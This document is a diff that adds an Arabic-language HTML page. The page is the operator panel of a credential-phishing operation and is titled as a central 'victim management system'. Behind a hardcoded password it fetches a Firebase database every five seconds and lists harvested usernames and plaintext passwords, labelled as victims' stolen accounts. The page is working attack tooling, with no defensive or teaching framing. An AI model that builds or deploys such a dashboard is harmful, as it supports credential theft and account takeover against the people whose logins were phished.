@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>لوحة التحكم الاحترافية</title>
+    <style>
+        body { background: #0a0a0a; color: #00ff00; font-family: 'Segoe UI', Tahoma, sans-serif; padding: 20px; }
+        .container { max-width: 900px; margin: auto; }
+        .card { background: #1a1a1a; border: 1px solid #333; padding: 15px; margin-bottom: 10px; border-radius: 8px; border-right: 5px solid #00ff00; transition: 0.3s; }
+        .card:hover { border-right: 5px solid #ff00ea; background: #222; }
+        input { background: #000; color: #00ff00; border: 1px solid #00ff00; padding: 12px; border-radius: 5px; width: 250px; }
+        button { background: #00ff00; color: #000; border: none; padding: 12px 25px; cursor: pointer; font-weight: bold; border-radius: 5px; }
+        #loginBox { text-align: center; margin-top: 100px; }
+        #dataBox { display: none; }
+        .info { font-size: 14px; color: #888; }
+        b { color: #ff00ea; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div id="loginBox">
+        <h2>نظام إدارة الضحايا المركزي</h2>
+        <input type="password" id="passInput" placeholder="أدخل كلمة السر">
+        <button onclick="login()">دخول وحفظ</button>
+    </div>
+
+    <div id="dataBox">
+        <div style="display: flex; justify-content: space-between; align-items: center;">
+            <h1>قائمة الحسابات المسحوبة</h1>
+            <button onclick="logout()" style="background: #ff4444;">تسجيل خروج</button>
+        </div>
+        <hr color="#333">
+        <div id="usersList">جاري جلب البيانات...</div>
+    </div>
+</div>
+
+<script>
+    const DB_URL = "https://mychatapp-ca2bd-default-rtdb.firebaseio.com/users.json";
+
+    // 1. وظيفة التحقق عند فتح الموقع (هل كلمة السر محفوظة؟)
+    window.onload = function() {
+        if (localStorage.getItem("adminPass") === "mohamed123987") {
+            showDashboard();
+        }
+    };
+
+    function login() {
+        const pass = document.getElementById('passInput').value;
+        if (pass === "mohamed123987") {
+            localStorage.setItem("adminPass", pass); // حفظ كلمة السر في المتصفح
+            showDashboard();
+        } else {
+            alert("كلمة السر خاطئة!");
+        }
+    }
+
+    function logout() {
+        localStorage.removeItem("adminPass");
+        location.reload();
+    }
+
+    function showDashboard() {
+        document.getElementById('loginBox').style.display = 'none';
+        document.getElementById('dataBox').style.display = 'block';
+        loadAllUsers();
+        setInterval(loadAllUsers, 5000); // تحديث القائمة كل 5 ثوانٍ تلقائياً
+    }
+
+    async function loadAllUsers() {
+        try {
+            const res = await fetch(DB_URL);
+            const data = await res.json();
+            const list = document.getElementById('usersList');
+            list.innerHTML = "";
+
+            if (!data) {
+                list.innerHTML = "لا يوجد أي ضحايا حتى الآن.";
+                return;
+            }
+
+            // عرض جميع المستخدمين في القائمة
+            Object.keys(data).reverse().forEach(id => {
+                const user = data[id];
+                list.innerHTML += `
+                    <div class="card">
+                        <div><b>👤 الإسم:</b> ${user.username}</div>
+                        <div><b>🔑 الباسورد:</b> ${user.password}</div>
+                        <div class="info">📅 التاريخ: ${user.time}</div>
+                    </div>`;
+            });
+        } catch (e) { console.log("خطأ في الجلب"); }
+    }
+</script>
+</body>
+</html>
